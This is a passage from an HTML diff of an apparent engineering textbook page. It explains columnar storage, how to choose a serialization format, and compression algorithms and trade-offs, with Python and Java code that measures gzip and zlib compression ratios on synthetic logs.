+  <div class="fig-frame">
+    <svg class="dg" viewBox="0 0 900 400" role="img" aria-label="The same four events stored two ways. Row-oriented JSON lines keep each event's fields together, so a query for one column must read every byte. Columnar storage keeps each column together: the matchId column SM101 SM101 SM101 SM102 becomes a dictionary plus the run-length-encoded codes 0 three times and 1 once. A query that needs matchId and points reads two of four columns and can skip row groups whose min and max statistics exclude the filter.">
+      <defs>
+        <marker id="cs-encoding-f2-ah" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0 L10,5 L0,10 z" class="ah-accent"/></marker>
+      </defs>
+      <text x="16" y="28" class="t-title">Same data, two layouts</text>
+      <text x="16" y="48" class="t-small t-muted">query: SELECT SUM(points) WHERE matchId = 'SM102'</text>
+      <line x1="450" y1="64" x2="450" y2="384" class="grid-line"/>
+
+      <text x="16" y="82" class="t-body">Row-oriented (JSON lines)</text>
+      <rect x="16" y="96" width="414" height="34" rx="6" class="box"/>
+      <text x="28" y="118" class="t-small">{ts:…01, matchId:SM101, player:A, points:2}</text>
+      <rect x="16" y="138" width="414" height="34" rx="6" class="box"/>
+      <text x="28" y="160" class="t-small">{ts:…02, matchId:SM101, player:B, points:1}</text>
+      <rect x="16" y="180" width="414" height="34" rx="6" class="box"/>
+      <text x="28" y="202" class="t-small">{ts:…03, matchId:SM101, player:A, points:3}</text>
+      <rect x="16" y="222" width="414" height="34" rx="6" class="box-accent"/>
+      <text x="28" y="244" class="t-small">{ts:…04, matchId:SM102, player:C, points:2}</text>
+      <text x="16" y="286" class="t-small t-trap">reads every byte of every row,</text>
+      <text x="16" y="304" class="t-small t-trap">including names repeated per row</text>
+      <text x="16" y="338" class="t-small t-muted">good for: writing one event, reading one event</text>
+
+      <text x="470" y="82" class="t-body">Columnar (Parquet, ORC)</text>
+      <rect x="470" y="96" width="90" height="160" rx="6" class="box-2"/>
+      <text x="515" y="118" text-anchor="middle" class="t-small t-muted">ts</text>
+      <text x="515" y="146" text-anchor="middle" class="t-small t-muted">…01</text>
+      <text x="515" y="172" text-anchor="middle" class="t-small t-muted">…02</text>
+      <text x="515" y="198" text-anchor="middle" class="t-small t-muted">…03</text>
+      <text x="515" y="224" text-anchor="middle" class="t-small t-muted">…04</text>
+      <rect x="572" y="96" width="96" height="160" rx="6" class="box-accent"/>
+      <text x="620" y="118" text-anchor="middle" class="t-small">matchId</text>
+      <text x="620" y="146" text-anchor="middle" class="t-small">SM101</text>
+      <text x="620" y="172" text-anchor="middle" class="t-small">SM101</text>
+      <text x="620" y="198" text-anchor="middle" class="t-small">SM101</text>
+      <text x="620" y="224" text-anchor="middle" class="t-small">SM102</text>
+      <rect x="680" y="96" width="90" height="160" rx="6" class="box-2"/>
+      <text x="725" y="118" text-anchor="middle" class="t-small t-muted">player</text>
+      <text x="725" y="146" text-anchor="middle" class="t-small t-muted">A</text>
+      <text x="725" y="172" text-anchor="middle" class="t-small t-muted">B</text>
+      <text x="725" y="198" text-anchor="middle" class="t-small t-muted">A</text>
+      <text x="725" y="224" text-anchor="middle" class="t-small t-muted">C</text>
+      <rect x="782" y="96" width="96" height="160" rx="6" class="box-accent"/>
+      <text x="830" y="118" text-anchor="middle" class="t-small">points</text>
+      <text x="830" y="146" text-anchor="middle" class="t-small">2</text>
+      <text x="830" y="172" text-anchor="middle" class="t-small">1</text>
+      <text x="830" y="198" text-anchor="middle" class="t-small">3</text>
+      <text x="830" y="224" text-anchor="middle" class="t-small">2</text>
+
+      <line x1="620" y1="256" x2="620" y2="284" class="edge-accent" marker-end="url(#cs-encoding-f2-ah)"/>
+      <text x="632" y="276" class="t-small t-muted">encode the column</text>
+      <rect x="470" y="288" width="408" height="58" rx="6" class="box"/>
+      <text x="484" y="310" class="t-small">dictionary: 0 = SM101, 1 = SM102</text>
+      <text x="484" y="332" class="t-small">run-length: (0 × 3), (1 × 1)   min SM101, max SM102</text>
+      <text x="470" y="372" class="t-small t-drill">reads 2 of 4 columns; skips blocks by min/max</text>
+    </svg>
+  </div>
+  <figcaption><b>Columnar storage reads less and compresses more.</b> On the right, a query touches only the two highlighted columns. Values in one column are similar, so dictionary and run-length encoding shrink them before a general compressor even starts, and per-chunk min/max statistics let the engine skip whole blocks.</figcaption>
+</figure>
+
+<p>Three mechanisms make columnar formats much smaller and faster for analytics:</p>
+<ol>
+  <li><strong>Column pruning.</strong> The engine reads only the columns the query names. A query on 2 of 40 columns reads roughly 5% of the data.</li>
+  <li><strong>Similar values sit together.</strong> A column of match IDs has a handful of distinct values; a column of timestamps increases steadily. Parquet applies <em>dictionary encoding</em> (store each distinct value once, then small integer codes), <em>run-length encoding</em> (“0, three times”), bit-packing and delta encoding <em>before</em> a general compressor (snappy, gzip or zstd) runs on each page. Each of these exploits redundancy that is spread out in a row layout and adjacent in a column layout.</li>
+  <li><strong>Statistics for skipping.</strong> Parquet files are split into row groups; each column chunk stores min and max values (and optionally a <a href="sys-structures.html#bloom">Bloom filter</a>). A filter <code>matchId = 'SM102'</code> skips every row group whose range cannot contain it. This is <em>predicate pushdown</em>.</li>
+</ol>
+
+<p>This matters directly in AWS. Athena bills by bytes scanned (around $5 per TB in many regions; check yours), so the same query on Parquet instead of gzipped JSON lines routinely costs a small fraction as much and runs faster. Amazon Data Firehose can convert incoming JSON records to Parquet or ORC on the way to S3, using a table schema from the Glue Data Catalog.</p>
+
+<p>The costs: columnar files are written in large batches, not one record at a time, and they are effectively immutable. A Lambda that writes a tiny Parquet file per invocation creates the <em>small files problem</em>: thousands of files with a few rows each, where per-file overhead (open, read footer, plan) dominates. Batch with Firehose, or compact periodically. Parquet is for data at rest that is read by column; it is not a message format. (The log-structured idea of “write sorted immutable files, merge later” is the same one behind <a href="sys-structures.html#lsm">LSM trees</a>.)</p>
+
+<details class="think">
+  <summary><span class="q">Why does a column of match IDs compress better in Parquet than the same IDs in gzipped JSON lines?</span></summary>
+  <div class="a"><p>In JSON lines, consecutive match IDs are separated by a timestamp, a request ID, a player name and points, so gzip sees the ID repeated at irregular distances surrounded by high-entropy noise. It can still reference earlier copies, but each reference costs bytes. In Parquet, the IDs are adjacent: dictionary encoding turns each into a 1–2 byte code, and run-length encoding collapses long runs into a single pair. The general compressor then runs on that already-small, highly regular data. Same information, better representation: the <a href="moves-search.html#representation">Change the representation</a> move, applied to storage.</p></div>
+</details>
+
+<h3 id="choose">Choosing a format</h3>
+
+<figure class="fig-wide">
+  <div class="fig-frame">
+    <svg class="dg" viewBox="0 0 900 490" role="img" aria-label="Format chooser. Start from who reads the bytes. People, browsers and partners: JSON with OpenAPI, IDs and money as strings. Spreadsheet users: CSV in UTF-8 with a BOM, or XLSX. Your own services over RPC: Protobuf with gRPC. Your own services over an event stream: Avro or Protobuf with a schema registry. Analytics engines: Parquet or ORC. Small devices without a schema: CBOR or MessagePack. Never use Java native serialization, pickle or unsafe YAML loaders across a trust boundary.">
+      <defs>
+        <marker id="cs-encoding-f3-ah" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0 L10,5 L0,10 z" class="ah"/></marker>
+        <marker id="cs-encoding-f3-acc" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0 L10,5 L0,10 z" class="ah-accent"/></marker>
+      </defs>
+      <text x="16" y="28" class="t-title">Which format? Start from the reader</text>
+      <text x="16" y="48" class="t-small t-muted">who reads the bytes decides more than speed does</text>
+
+      <rect x="16" y="203" width="170" height="64" rx="10" class="box-accent"/>
+      <text x="101" y="230" text-anchor="middle" class="t-body">Who reads</text>
+      <text x="101" y="250" text-anchor="middle" class="t-body">these bytes?</text>
+
+      <line x1="186" y1="235" x2="236" y2="87" class="edge" marker-end="url(#cs-encoding-f3-ah)"/>
+      <line x1="186" y1="235" x2="236" y2="145" class="edge" marker-end="url(#cs-encoding-f3-ah)"/>
+      <line x1="186" y1="235" x2="236" y2="203" class="edge" marker-end="url(#cs-encoding-f3-ah)"/>
+      <line x1="186" y1="235" x2="236" y2="261" class="edge" marker-end="url(#cs-encoding-f3-ah)"/>
+      <line x1="186" y1="235" x2="236" y2="319" class="edge" marker-end="url(#cs-encoding-f3-ah)"/>
+      <line x1="186" y1="235" x2="236" y2="377" class="edge" marker-end="url(#cs-encoding-f3-ah)"/>
+
+      <rect x="240" y="64" width="246" height="46" rx="8" class="box"/>
+      <text x="363" y="92" text-anchor="middle">People, browsers, partners</text>
+      <rect x="240" y="122" width="246" height="46" rx="8" class="box"/>
+      <text x="363" y="150" text-anchor="middle">Spreadsheet users</text>
+      <rect x="240" y="180" width="246" height="46" rx="8" class="box"/>
+      <text x="363" y="208" text-anchor="middle">Your services: RPC</text>
+      <rect x="240" y="238" width="246" height="46" rx="8" class="box"/>
+      <text x="363" y="266" text-anchor="middle">Your services: events</text>
+      <rect x="240" y="296" width="246" height="46" rx="8" class="box"/>
+      <text x="363" y="324" text-anchor="middle">Analytics: Athena, Spark</text>
+      <rect x="240" y="354" width="246" height="46" rx="8" class="box"/>
+      <text x="363" y="382" text-anchor="middle">Small devices, no schema</text>
+
+      <line x1="486" y1="87" x2="536" y2="87" class="edge-accent" marker-end="url(#cs-encoding-f3-acc)"/>
+      <line x1="486" y1="145" x2="536" y2="145" class="edge-accent" marker-end="url(#cs-encoding-f3-acc)"/>
+      <line x1="486" y1="203" x2="536" y2="203" class="edge-accent" marker-end="url(#cs-encoding-f3-acc)"/>
+      <line x1="486" y1="261" x2="536" y2="261" class="edge-accent" marker-end="url(#cs-encoding-f3-acc)"/>
+      <line x1="486" y1="319" x2="536" y2="319" class="edge-accent" marker-end="url(#cs-encoding-f3-acc)"/>
+      <line x1="486" y1="377" x2="536" y2="377" class="edge-accent" marker-end="url(#cs-encoding-f3-acc)"/>
+
+      <rect x="540" y="64" width="344" height="46" rx="8" class="box-drill"/>
+      <text x="556" y="83">JSON + OpenAPI</text>
+      <text x="556" y="101" class="t-small t-muted">IDs and money as strings</text>
+      <rect x="540" y="122" width="344" height="46" rx="8" class="box-drill"/>
+      <text x="556" y="141">CSV (UTF-8 + BOM) or XLSX</text>
+      <text x="556" y="159" class="t-small t-muted">quote fields; defuse leading = + - @</text>
+      <rect x="540" y="180" width="344" height="46" rx="8" class="box-drill"/>
+      <text x="556" y="199">Protobuf over gRPC</text>
+      <text x="556" y="217" class="t-small t-muted">field numbers are the contract</text>
+      <rect x="540" y="238" width="344" height="46" rx="8" class="box-drill"/>
+      <text x="556" y="257">Avro or Protobuf + registry</text>
+      <text x="556" y="275" class="t-small t-muted">or versioned JSON + JSON Schema</text>
+      <rect x="540" y="296" width="344" height="46" rx="8" class="box-drill"/>
+      <text x="556" y="315">Parquet or ORC</text>
+      <text x="556" y="333" class="t-small t-muted">columnar; snappy or zstd inside</text>
+      <rect x="540" y="354" width="344" height="46" rx="8" class="box-drill"/>
+      <text x="556" y="373">CBOR or MessagePack</text>
+      <text x="556" y="391" class="t-small t-muted">binary JSON: real ints, raw bytes</text>
+
+      <rect x="16" y="424" width="868" height="44" rx="8" class="box-trap"/>
+      <text x="32" y="451" class="t-small t-trap">Never across a trust boundary: Java ObjectInputStream, pickle, YAML loaders that build arbitrary types</text>
+    </svg>
+  </div>
+  <figcaption><b>The reader decides the format.</b> Read left to right: identify who consumes the bytes, take the default on the right, and deviate only for a measured reason. The red bar applies to every row.</figcaption>
+</figure>
+
+<div class="table-wrap">
+<table>
+  <thead><tr><th>Format</th><th>Schema</th><th>Size</th><th>Human-readable</th><th>Evolution story</th><th>Where you meet it</th></tr></thead>
+  <tbody>
+    <tr><td>JSON</td><td>Optional (JSON Schema)</td><td>Large</td><td>Yes</td><td>By convention; tolerant readers</td><td>APIs, events, logs, config</td></tr>
+    <tr><td>CSV</td><td>None</td><td>Medium</td><td>Yes</td><td>Column order and headers only</td><td>Exports, finance, data drops</td></tr>
+    <tr><td>Protobuf</td><td>Required (<code>.proto</code>)</td><td>Small</td><td>No</td><td>Field numbers; strong</td><td>gRPC, internal events</td></tr>
+    <tr><td>Avro</td><td>Required, travels with data or registry</td><td>Smallest</td><td>No</td><td>Name-based resolution with defaults; strong</td><td>Kafka, data lakes</td></tr>
+    <tr><td>MessagePack / CBOR</td><td>None</td><td>Medium</td><td>No</td><td>Same as JSON</td><td>Devices, WebAuthn, log forwarding</td></tr>
+    <tr><td>Parquet / ORC</td><td>Embedded in file</td><td>Very small at rest</td><td>No</td><td>Add nullable columns; engines merge schemas</td><td>Athena, Spark, Redshift Spectrum</td></tr>
+  </tbody>
+</table>
+</div>
+
+<h2 id="compression">Compression</h2>
+
+<h3 id="why-compression-works">Why it works: redundancy and surprise</h3>
+
+<p>Look at one of your structured log lines: <code>{"ts":"2026-06-01T12:04:31.552Z","level":"INFO","service":"scorer",…}</code>. Of its 150-odd bytes, most are predictable: the keys repeat on every line, <code>"level":"INFO"</code> is almost always the same, the date changes once a day. A compressor finds what is predictable and spends fewer bits on it. What is left is the surprising part: the request ID, the milliseconds, the latency.</p>
+
+<p>That is the intuition behind <strong>entropy</strong>, Claude Shannon’s 1948 measure of information: the average number of bits you genuinely need per symbol, given how predictable the symbols are. A fair coin flip needs 1 bit. A coin that lands heads 99% of the time needs far less on average, because you can describe long runs of heads cheaply. No lossless compressor can beat the entropy of the source on average. So the compression ratio is not a property of the algorithm alone; it is mostly a property of your data.</p>
+
+<p>Two families of tricks do almost all the work:</p>
+<ul>
+  <li><strong>Back-references</strong> (the LZ77 family, Lempel and Ziv, 1977): instead of writing <code>"service":"scorer"</code> again, write “copy 18 bytes from 156 bytes back”. The compressor keeps a sliding <em>window</em> of recent data to search; bigger windows find more repeats and cost more memory and time.</li>
+  <li><strong>Entropy coding</strong> (Huffman coding, arithmetic coding, and the newer ANS/FSE coders): give frequent symbols short codes and rare ones long codes, like Morse code giving <code>E</code> a single dot.</li>
+</ul>
+
+<p>Every general-purpose compressor you use is some mix of the two, tuned for a different point on the speed/ratio curve.</p>
+
+<details class="think">
+  <summary><span class="q">Someone claims their new algorithm makes every file smaller by at least one byte. Without looking at it, how do you know they are wrong?</span></summary>
+  <div class="a"><p><a href="moves-proof.html#pigeonhole">Pigeonhole</a>. There are 2<sup>n</sup> different files of n bits, but only 2<sup>n</sup> − 1 files shorter than n bits (all lengths 0 to n − 1 together). A lossless compressor must map different inputs to different outputs, or it could not decompress them. 2<sup>n</sup> inputs cannot fit into 2<sup>n</sup> − 1 shorter outputs, so at least one input does not shrink. In practice, compressors make most <em>real</em> files smaller and make random-looking files (encrypted data, already-compressed data) slightly bigger. That is exactly what the code below measures.</p></div>
+</details>
+
+<h3 id="lossless-lossy">Lossless and lossy</h3>
+
+<p><strong>Lossless</strong> compression returns the exact original bytes: gzip, zstd, brotli, lz4, snappy, PNG, FLAC. Everything in your backend that holds data you will parse later must be lossless. <strong>Lossy</strong> compression throws away information a human will not miss: JPEG, WebP (lossy mode), MP3, AAC, H.264. It reaches far higher ratios on images, audio and video. Two practical consequences: never use a lossy format for anything a program will compare byte for byte (a screenshot used as a test oracle, a scanned document whose hash you store), and never re-encode lossy media repeatedly, because each generation loses more.</p>
+
+<h3 id="families">The algorithms you will actually choose between</h3>
+
+<div class="table-wrap">
+<table>
+  <thead><tr><th>Algorithm</th><th>Design point</th><th>Levels</th><th>Where you meet it</th></tr></thead>
+  <tbody>
+    <tr><td><strong>gzip / DEFLATE / zlib</strong></td><td>LZ77 (32 KB window) + Huffman. Universal, mid ratio, slow-ish to compress at high levels.</td><td>1–9, default 6</td><td>HTTP, <code>.gz</code> files, CloudWatch Logs payloads, PNG, ZIP</td></tr>
+    <tr><td><strong>zstd</strong> (Zstandard)</td><td>LZ77 + Huffman + FSE. Better ratio than gzip at much higher speed; very fast decompression at every level.</td><td>Negative (fastest) to 19, 20–22 with <code>--ultra</code>; default 3</td><td>Kafka, Parquet, RocksDB, Linux packages, newer HTTP clients</td></tr>
+    <tr><td><strong>brotli</strong></td><td>LZ77 + Huffman + context modelling + a built-in dictionary of common web strings.</td><td>0–11</td><td>HTTP (<code>br</code>), web assets, CloudFront</td></tr>
+    <tr><td><strong>lz4</strong></td><td>LZ77 only, no entropy stage. Lower ratio, extremely fast both ways.</td><td>Fast mode, plus HC levels</td><td>Kafka, Cassandra (default), ZFS, in-memory caches</td></tr>
+    <tr><td><strong>snappy</strong></td><td>LZ77 only, from Google, built for speed and predictable CPU.</td><td>None</td><td>Parquet (Spark’s default codec), Kafka, older Hadoop and LevelDB</td></tr>
+    <tr><td>xz / LZMA, bzip2</td><td>High ratio, slow. bzip2’s blocks are splittable for Hadoop-style processing.</td><td>Various</td><td>Archives, distribution tarballs</td></tr>
+  </tbody>
+</table>
+</div>
+
+<p>zstd deserves a closer look because it is the default answer for new internal systems. Three features matter:</p>
+<ul>
+  <li><strong>Levels span the whole curve.</strong> Level 1 competes with lz4-class speeds at a gzip-class ratio; level 19 competes with xz. You can tune without changing libraries.</li>
+  <li><strong>Dictionaries for small messages.</strong> A 300-byte JSON event barely compresses on its own: there is no history inside it to reference. zstd can <em>train</em> a dictionary on thousands of sample messages (<code>zstd --train</code>), and then each small message is compressed against that shared dictionary. Both sides need the same dictionary, so version it like a schema. This is the main tool when you want to compress individual Kinesis records or cache values rather than large batches.</li>
+  <li><strong>Long-distance matching</strong> (<code>--long</code>) widens the window to hundreds of megabytes for data with repeats far apart, such as a backup of many similar files.</li>
+</ul>
+
+<p>Library support: Python 3.14 added <code>compression.zstd</code> to the standard library; earlier versions use the <code>zstandard</code> package. Java has no zstd in the JDK; <code>zstd-jni</code> is the common binding. The JDK ships only DEFLATE (<code>java.util.zip</code>), which is why the runnable code here uses gzip and zlib.</p>
+
+<div class="code-tabs">
+<pre><code class="language-python">import gzip
+import os
+import random
+import time
+import zlib
+
+
+def ratio(original: bytes, compressed: bytes) -&gt; float:
+    return len(original) / len(compressed)
+
+
+if __name__ == "__main__":
+    # Repetitive: structured log lines, the kind CloudWatch and S3 are full of.
+    rng = random.Random(7)
+    lines = [f'{{"ts":"2026-06-01T12:{rng.randrange(60):02d}:{rng.randrange(60):02d}.{rng.randrange(1000):03d}Z",'
+             f'"level":"INFO","service":"scorer","requestId":"{rng.getrandbits(64):016x}",'
+             f'"matchId":"SM{rng.randrange(100, 140)}","msg":"point recorded","latencyMs":{rng.randrange(2, 900)}}}\n'
+             for _ in range(5000)]
+    logs = "".join(lines).encode("utf-8")
+    noise = os.urandom(len(logs))   # stand-in for JPEG, ZIP, encrypted or already-compressed bytes
+
+    for level in (1, 6, 9):
+        t0 = time.perf_counter()
+        c = zlib.compress(logs, level)
+        ms = (time.perf_counter() - t0) * 1000
+        print(f"logs  level {level}: {len(logs):,} -&gt; {len(c):,} bytes, ratio {ratio(logs, c):.1f}, {ms:.0f} ms")
+    c_logs = gzip.compress(logs)
+    c_noise = gzip.compress(noise)
+    print(f"noise gzip:     {len(noise):,} -&gt; {len(c_noise):,} bytes, ratio {ratio(noise, c_noise):.3f}")
+    assert ratio(logs, c_logs) &gt; 4           # redundancy compresses well
+    assert len(c_noise) &gt; len(noise)         # random bytes come out slightly bigger
+
+    # Compressing twice: the first pass removed the redundancy the second needs.
+    twice = gzip.compress(c_logs)
+    print(f"gzip twice:     {len(c_logs):,} -&gt; {len(twice):,} bytes")
+    assert len(twice) &gt; 0.97 * len(c_logs)
+
+    # Tiny payloads: gzip adds an 18-byte header and trailer before any savings.
+    tiny = b'{"ok":true}'
+    assert len(gzip.compress(tiny)) &gt; len(tiny)
+    print(f"tiny:           {len(tiny)} -&gt; {len(gzip.compress(tiny))} bytes")
+
+    # Round trip, and the formats differ only in framing around the same DEFLATE data.
+    assert gzip.decompress(c_logs) == logs
+    raw = zlib.compressobj(6, zlib.DEFLATED, -15)          # negative wbits: raw DEFLATE
+    raw_bytes = raw.compress(logs) + raw.flush()
+    assert len(zlib.compress(logs, 6)) == len(raw_bytes) + 6   # zlib: 2-byte header + Adler-32
+    print("all checks passed")</code></pre>
+<pre><code class="language-java">import java.io.ByteArrayOutputStream;
+import java.io.IOException;
+import java.nio.charset.StandardCharsets;
+import java.util.Random;
+import java.util.zip.Deflater;
+import java.util.zip.GZIPInputStream;
+import java.util.zip.GZIPOutputStream;
+
+public class CompressionRatios {
+    static void check(boolean ok, String msg) { if (!ok) throw new AssertionError(msg); }
+
+    static byte[] gzip(byte[] data) throws IOException {
+        ByteArrayOutputStream out = new ByteArrayOutputStream();
+        try (GZIPOutputStream gz = new GZIPOutputStream(out)) { gz.write(data); }   // level 6 by default
+        return out.toByteArray();
+    }
+
+    static byte[] gunzip(byte[] data) throws IOException {
+        try (GZIPInputStream in = new GZIPInputStream(new java.io.ByteArrayInputStream(data))) {
+            return in.readAllBytes();
+        }
+    }
+
+    static byte[] deflate(byte[] data, int level) {
+        Deflater d = new Deflater(level);
+        d.setInput(data);
+        d.finish();
+        ByteArrayOutputStream out = new ByteArrayOutputStream();
+        byte[] buf = new byte[64 * 1024];
+        while (!d.finished()) out.write(buf, 0, d.deflate(buf));
+        d.end();                                     // frees native memory; easy to forget
+        return out.toByteArray();
+    }
+
+    public static void main(String[] args) throws IOException {
+        Random rng = new Random(7);
+        StringBuilder sb = new StringBuilder();
+        for (int i = 0; i &lt; 5000; i++) {
+            sb.append(String.format(
+                "{\"ts\":\"2026-06-01T12:%02d:%02d.%03dZ\",\"level\":\"INFO\",\"service\":\"scorer\","
+                + "\"requestId\":\"%016x\",\"matchId\":\"SM%d\",\"msg\":\"point recorded\",\"latencyMs\":%d}%n",
+                rng.nextInt(60), rng.nextInt(60), rng.nextInt(1000), rng.nextLong(),
+                100 + rng.nextInt(40), 2 + rng.nextInt(898)));
+        }
+        byte[] logs = sb.toString().getBytes(StandardCharsets.UTF_8);
+        byte[] noise = new byte[logs.length];
+        rng.nextBytes(noise);                         // stand-in for JPEG, ZIP or encrypted bytes
+
+        for (int level : new int[] {1, 6, 9}) {
+            long t0 = System.nanoTime();
+            byte[] c = deflate(logs, level);
+            long ms = (System.nanoTime() - t0) / 1_000_000;
+            System.out.printf("logs  level %d: %,d -&gt; %,d bytes, ratio %.1f, %d ms%n",
+                level, logs.length, c.length, (double) logs.length / c.length, ms);
+        }
+        byte[] gLogs = gzip(logs);
+        byte[] gNoise = gzip(noise);
+        System.out.printf("noise gzip:     %,d -&gt; %,d bytes%n", noise.length, gNoise.length);
+        check((double) logs.length / gLogs.length &gt; 4, "logs compress well");
+        check(gNoise.length &gt; noise.length, "random bytes grow");
+
+        byte[] twice = gzip(gLogs);
+        System.out.printf("gzip twice:     %,d -&gt; %,d bytes%n", gLogs.length, twice.length);
+        check(twice.length &gt; 0.97 * gLogs.length, "second pass gains nothing");
+
+        byte[] tiny = "{\"ok\":true}".getBytes(StandardCharsets.UTF_8);
+        check(gzip(tiny).length &gt; tiny.length, "tiny payload grows");
+        check(java.util.Arrays.equals(gunzip(gLogs), logs), "round trip");
+        System.out.println("all checks passed");
+    }
+}</code></pre>
+</div>
+<p class="code-note">On one laptop run, level 1 took about 2–3 ms, level 6 about 5 ms and level 9 about 15 ms for the same 780 KB: level 9 cost three times the CPU of level 6 for about 6% smaller output. The 16 random hex characters per line (the request ID) are the part that cannot compress, and they dominate the compressed size. Your timings will differ; the shape will not.</p>
+
+<p>Three results to remember from that run. Structured logs compressed about 7×. Random bytes, the stand-in for JPEG, ZIP or encrypted data, came out <em>258 bytes bigger</em>. And gzipping the gzip output also made it bigger: the first pass removed the redundancy the second pass would need.</p>
+
+<div class="misfit" id="ff-enc-zip-twice">
+  <p class="misfit-head"><span>Looks like it fits</span>Compressing twice (or compressing compressed data) for extra savings</p>
+  <dl>
+    <dt>Why it tempts</dt><dd>If one pass saved 85%, a second pass should save something. And it is one more line of code.</dd>
+    <dt class="fail">Why it fails</dt><dd>Good compressed output looks random: its redundancy is gone. A second pass finds nothing to reference and adds its own header. The same applies to gzipping JPEG, PNG, MP4, ZIP, Parquet files or encrypted blobs.</dd>
+    <dt>Breaking input</dt><dd>gzip output of 109,637 bytes, gzipped again: 109,690 bytes (measured above).</dd>
+    <dt class="instead">Use instead</dt><dd>One pass with a stronger setting (higher zstd level, a dictionary, or <code>--long</code>). If a second pass ever helps, it is telling you the first compressor’s window was too small for your data.</dd>
+    <dt>Tell-tale sign</dt><dd>A pipeline step that compresses without checking the content type, or a <code>.gz</code> inside a <code>.zip</code>.</dd>
+  </dl>
+</div>
+
+<h3 id="tradeoffs">Ratio versus CPU versus latency</h3>
+
+<p>Every compression decision trades three things: how many bytes you save (ratio), how much CPU it costs to compress and to decompress, and what that does to latency. The right point depends on where your bottleneck is.</p>
+
+<figure class="fig-wide">
+  <div class="fig-frame">
+    <svg class="dg" viewBox="0 0 900 450" role="img" aria-label="Illustrative chart of compression ratio against compression speed on a log scale. Fast codecs lz4 and snappy sit at the bottom right: very fast, ratio about 2. zstd level 1 and level 3 sit at the top right of the fast group: fast and a ratio near 3. gzip level 1 is slower than zstd level 1 with a lower ratio, and gzip level 6 is slower again. zstd level 19 and brotli level 11 sit top left: highest ratio, slowest compression. The positions follow the shape of the zstd project's published benchmark; they are not measurements of your data.">
+      <text x="16" y="28" class="t-title">Compression ratio versus compression speed</text>
+      <text x="16" y="48" class="t-small t-muted">illustrative positions, after the shape of public benchmarks on a mixed corpus; not your data</text>
+
+      <line x1="120" y1="380" x2="860" y2="380" class="edge"/>
+      <line x1="120" y1="100" x2="120" y2="380" class="edge"/>
+      <line x1="367" y1="100" x2="367" y2="380" class="grid-line"/>
+      <line x1="613" y1="100" x2="613" y2="380" class="grid-line"/>
+      <line x1="860" y1="100" x2="860" y2="380" class="grid-line"/>
+      <line x1="120" y1="310" x2="860" y2="310" class="grid-line"/>
+      <line x1="120" y1="240" x2="860" y2="240" class="grid-line"/>
+      <line x1="120" y1="170" x2="860" y2="170" class="grid-line"/>
+      <line x1="120" y1="100" x2="860" y2="100" class="grid-line"/>
+
+      <text x="110" y="384" text-anchor="end" class="t-small t-muted">2.0</text>
+      <text x="110" y="314" text-anchor="end" class="t-small t-muted">2.5</text>
+      <text x="110" y="244" text-anchor="end" class="t-small t-muted">3.0</text>
+      <text x="110" y="174" text-anchor="end" class="t-small t-muted">3.5</text>
+      <text x="110" y="104" text-anchor="end" class="t-small t-muted">4.0</text>
+      <text x="16" y="244" class="t-small t-muted">ratio</text>
+
+      <text x="120" y="400" text-anchor="middle" class="t-small t-muted">1</text>
+      <text x="367" y="400" text-anchor="middle" class="t-small t-muted">10</text>
+      <text x="613" y="400" text-anchor="middle" class="t-small t-muted">100</text>
+      <text x="860" y="400" text-anchor="middle" class="t-small t-muted">1000</text>
+      <text x="490" y="428" text-anchor="middle" class="t-small t-muted">compression speed, MB/s per core (log scale) → faster</text>
+
+      <circle cx="140" cy="142" r="6" class="fill-muted"/>
+      <text x="152" y="138" class="t-small">brotli -11</text>
+      <circle cx="238" cy="156" r="6" class="fill-accent"/>
+      <text x="250" y="152" class="t-small">zstd -19</text>
+      <circle cx="484" cy="226" r="6" class="fill-trap"/>
+      <text x="496" y="230" class="t-small">gzip -6</text>
+      <circle cx="613" cy="276" r="6" class="fill-trap"/>
+      <text x="603" y="296" text-anchor="end" class="t-small">gzip -1</text>
+      <circle cx="741" cy="226" r="6" class="fill-accent"/>
+      <text x="731" y="212" text-anchor="end" class="t-small">zstd -3</text>
+      <circle cx="786" cy="254" r="6" class="fill-accent"/>
+      <text x="798" y="258" class="t-small">zstd -1</text>
+      <circle cx="822" cy="366" r="6" class="fill-drill"/>
+      <text x="828" y="352" class="t-small">lz4</text>
+      <circle cx="796" cy="370" r="6" class="fill-drill"/>
+      <text x="784" y="374" text-anchor="end" class="t-small">snappy</text>
+
+      <text x="136" y="198" class="t-small t-muted">archive tier:</text>
+      <text x="136" y="214" class="t-small t-muted">compress once, read many</text>
+      <text x="852" y="328" text-anchor="end" class="t-small t-muted">hot path: Kafka, RocksDB, caches</text>
+    </svg>
+  </div>
+  <figcaption><b>Higher ratio costs compression speed, but not evenly.</b> Up and to the right is better. zstd dominates gzip: at level 1 or 3 it is both faster and smaller. gzip -6 and zstd -3 are the libraries’ default levels. lz4 and snappy give up ratio for speed. The top-left codecs make sense when you compress once and read many times. Decompression is fast for all of these and especially for zstd and lz4. (gzip -9 is not shown: it sits just above -6, at roughly a third of the speed.)</figcaption>
+</figure>
+
+<p>A <a href="sys-napkin.html">napkin estimate</a> settles most arguments. Take a 4 MB JSON response:</p>
+<ul>
+  <li>Compressing at gzip level 9 at roughly 50 MB/s (the laptop run above) costs about 80 ms of CPU; at level 1, around 10 ms. A small container vCPU, or a Lambda with little memory, is slower.</li>
+  <li>Sending 4 MB across a 1 Gbit/s link inside a region takes about 32 ms; sending 600 KB takes about 5 ms. So on a fast internal network, level 9 spends 80 ms to save 27 ms. Level 1 roughly breaks even.</li>
+  <li>Sending 4 MB to a phone on a 10 Mbit/s connection takes about 3.2 seconds; 600 KB takes about half a second. Here any level wins by a mile.</li>
+</ul>
+
+<p>So compression helps when the link is slow relative to the CPU (users on mobile networks, cross-region transfers, storage you pay for by the byte) and can hurt when the link is fast and CPU is the scarce resource. Lambda makes the CPU side visible: CPU share scales with configured memory, and AWS documents one full vCPU at 1,769 MB. A 256 MB function compresses several times slower than a 2 GB one.</p>
+
+<h3 id="when-not">When not to compress</h3>
+
+<ul>
+  <li><strong>Already-compressed or encrypted content:</strong> JPEG, PNG, MP4, ZIP, <code>.gz</code>, Parquet files, anything encrypted. Expect zero gain and pay the CPU anyway.</li>
